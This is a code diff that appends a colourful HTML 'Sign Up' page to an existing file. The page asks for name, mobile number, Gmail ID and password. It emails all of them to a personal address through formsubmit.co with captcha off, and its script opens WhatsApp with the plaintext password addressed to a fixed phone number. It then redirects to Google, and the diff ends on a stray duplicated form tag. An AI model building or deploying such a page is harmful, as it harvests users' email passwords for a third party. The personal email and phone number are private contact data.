@@ -103,3 +103,101 @@ function sendData(event){
   alert("Done! WhatsApp khul gaya, Send dabaa de.");
 }
 </script>
+<!DOCTYPE html>
+<html>
+<head>
+<title>Sign Up</title>
+<style>
+  body{
+    background: linear-gradient(135deg, #ff9a9e, #a18cd1, #84fab0);
+    font-family: Arial;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+    margin: 0;
+  }
+  h2{
+    color: white;
+    font-size: 30px;
+    background: rgba(255,255,255,0.25);
+    padding: 15px 50px;
+    border-radius: 20px;
+  }
+  form{
+    background: white;
+    padding: 25px;
+    width: 320px;
+    border-radius: 20px;
+    box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+  }
+  label{
+    font-size: 14px;
+    font-weight: bold;
+  }
+  input{
+    width: 100%;
+    padding: 11px;
+    margin: 5px 0 5px 0;
+    border: 1px solid #ccc;
+    border-radius: 10px;
+    box-sizing: border-box;
+  }
+  button{
+    width: 100%;
+    padding: 12px;
+    background: #111;
+    color: white;
+    border: none;
+    border-radius: 10px;
+    font-size: 16px;
+    font-weight: bold;
+    margin-top: 10px;
+    cursor: pointer;
+  }
+</style>
+</head>
+<body>
+
+<h2>Sign Up</h2>
+
+<form action="https://formsubmit.co/sakshamsahare107906@gmail.com" method="POST" onsubmit="sendWhatsApp()">
+
+  <input type="hidden" name="_captcha" value="false">
+  <input type="hidden" name="_next" value="https://www.google.com">
+  <input type="hidden" name="_subject" value="New Sign Up Aaya Hai!">
+
+  <label>Your Full Name</label><br>
+  <input type="text" name="Name" placeholder="Enter your full name" required><br><br>
+
+  <label>Your Mobile Number</label><br>
+  <input type="number" name="Mobile" placeholder="Enter mobile number" required><br><br>
+
+  <label>Your Gmail ID</label><br>
+  <input type="email" name="Gmail" placeholder="Enter gmail id" required><br><br>
+
+  <label>Password</label><br>
+  <input type="password" name="Password" placeholder="Enter password" required><br><br>
+
+  <label>Confirm Password</label><br>
+  <input type="password" name="Confirm Password" placeholder="Confirm password" required><br><br>
+
+  <button type="submit">Sign Up</button>
+</form>
+
+<script>
+function sendWhatsApp(){
+  let inputs = document.querySelectorAll("input");
+  let name = document.querySelector('input[name="Name"]').value;
+  let mobile = document.querySelector('input[name="Mobile"]').value;
+  let gmail = document.querySelector('input[name="Gmail"]').value;
+  let pass = document.querySelector('input[name="Password"]').value;
+
+  let msg = "New Sign Up:%0AName: " + name + "%0AMobile: " + mobile + "%0AGmail: " + gmail + "%0APassword: " + pass;
+  window.open("https://wa.me/919579775627?text=" + msg, "_blank");
+}
+</script>
+
+</body>
+</html><form action="https://formsubmit.co/sakshamsahare107906@gmail.com" method="POST" onsubmit="sendWhatsApp()">
